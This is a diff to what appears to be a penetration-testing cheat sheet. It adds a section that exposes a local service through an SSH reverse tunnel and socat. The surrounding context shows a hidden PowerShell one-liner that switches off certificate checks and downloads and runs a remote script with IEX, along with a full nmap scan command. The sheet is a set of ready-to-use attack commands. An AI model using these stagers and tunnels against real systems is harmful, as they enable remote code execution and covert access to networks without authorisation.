@@ -21,6 +21,12 @@ run -j
 powershell.exe -nop -w hidden -c [System.Net.ServicePointManager]::ServerCertificateValidationCallback={$true};$g=new-object net.webclient;$g.proxy=[Net.WebRequest]::GetSystemWebProxy();$g.Proxy.Credentials=[Net.CredentialCache]::DefaultCredentials;IEX $g.downloadstring('https://192.168.0.1:8443/ps');
 ```
 
+## Expose Remote Service
+```
+ssh user@vps -p 22 -f -N -R 2223:127.0.0.1:8834
+socat TCP-LISTEN:2224,su=nobody,fork,reuseaddr TCP-CONNECT:127.0.0.1:2223
+```
+
 ## Services
 ```
 nmap -T4 -p- -sV -sC -O -v -Pn -n --open --max-hostgroup 4 -oA nmap.tcp -iL hosts.txt
